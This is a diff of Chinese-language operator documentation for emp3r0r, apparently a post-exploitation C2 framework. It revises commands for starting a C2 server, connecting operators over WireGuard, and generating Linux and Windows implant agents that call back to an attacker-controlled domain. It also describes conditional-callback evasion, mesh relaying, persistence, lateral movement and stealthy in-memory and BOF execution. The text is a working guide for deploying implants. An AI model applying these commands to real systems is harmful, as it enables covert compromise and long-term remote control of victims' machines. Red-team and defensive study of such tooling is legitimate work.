@@ -14,30 +14,36 @@ emp3r0r server --c2-hosts 'your.domain.com' --port 12345 --operators 2
 然后，作为操作员连接：
 
 ```bash
-emp3r0r client --c2-port 12345 --server-wg-key 'key...' --c2-host your.domain.com
+emp3r0r client --c2-port 12345 \
+    --server-wg-key 'server_wg_pubkey...' \
+    --server-wg-ip '10.10.0.1' \
+    --operator-wg-ip '10.10.0.2' \
+    --operator-wg-key 'operator_wg_private_key...' \
+    --c2-host <C2_PUBLIC_IP>
 ```
 
 > [!NOTE]
 > 在开始生成 agent 之前，请考虑在控制台的“可自定义传输 (Customizable Transport)”部分或在 `generate` 期间自定义您的传输路径。
 
-## 2. 生成 Agent（启用条件 C2）
+## 2. 生成 Agent
 
-在控制台生成 agent，并设置指示器 URL + 非零等待窗口，使 agent 仅在指示器在线时呼叫 C2。
+在控制台生成 agent，并根据需要选择 payload 与传输参数。
 
 ```bash
 # 在 emp3r0r 控制台
-generate --type linux_executable --arch amd64 \
-    --indicator https://example.com/ok.txt \
-    --indicator-wait-min 60 --indicator-wait-max 180
+generate --type linux_executable --arch amd64 --cc your.domain.com
 ```
 
 常用标志：
 
 - `--type`: Payload 类型 (`linux_executable`, `linux_so`, `windows_executable`, `windows_dll`)。
 - `--arch`: 目标架构 (`amd64`, `386`, `arm64` 等)。
-- `--indicator`: agent 连 C2 前轮询的 URL。
-- `--indicator-wait-min/--indicator-wait-max`: 轮询回退区间；**wait-max 必须 > 0** 才会启用条件 C2。
-- 其他：`--cc`、`--proxy`、`--cdn`、`--kcp` 按需组合。
+- `--cc`: C2 地址（必填）。
+- `--p2p`、`--direct-c2`、`--peers`: Mesh 模式（网关/静默节点）。
+- `--p2p-transport`: Mesh hop 传输（默认 `mtls`，或 `kcp`）。
+- 其他：`--proxy`、`--cdn`、`--kcp` 按需组合。
+
+条件 C2 通过 `emp3r0r.json` 控制（`PreflightURL`、`PreflightIntervalMin`、`PreflightIntervalMax`）。
 
 生成的 agent 保存在 `~/.emp3r0r` 工作目录。
 
@@ -138,7 +144,7 @@ run
 
 ## 5. 执行与连通性
 
-Agent 现在将检查您的**条件 C2 指示器**（如果已配置）。在指示器上线且随机等待窗口结束之前，它不会联系 C2 服务器。
+若在配置中启用了条件 C2，agent 会先进行 preflight 检查，再建立完整 C2 通道。
 
 连接成功后，您将在 `emp3r0r` 控制台中看到通知。
 
@@ -205,8 +211,8 @@ run
 ```
 
 - **内存辅助功能**：
-    - 使用 `sysinfo` 快速概览系统。
-    - 使用 `mem://` 前缀进行基于内存的加密文件操作（例如 `put local_file mem://secret`）。
+  - 使用 `sysinfo` 快速概览系统。
+  - 使用 `mem://` 前缀进行基于内存的加密文件操作（例如 `put local_file mem://secret`）。
 - **横向移动**：使用 `listener` 模块在内部提供 stager/payload。
 - **持久化**：使用 `get_persistence` 模块。
 - **BOF 模块**：使用 **Linux/Windows BOF** 隐蔽地执行小型专用任务。
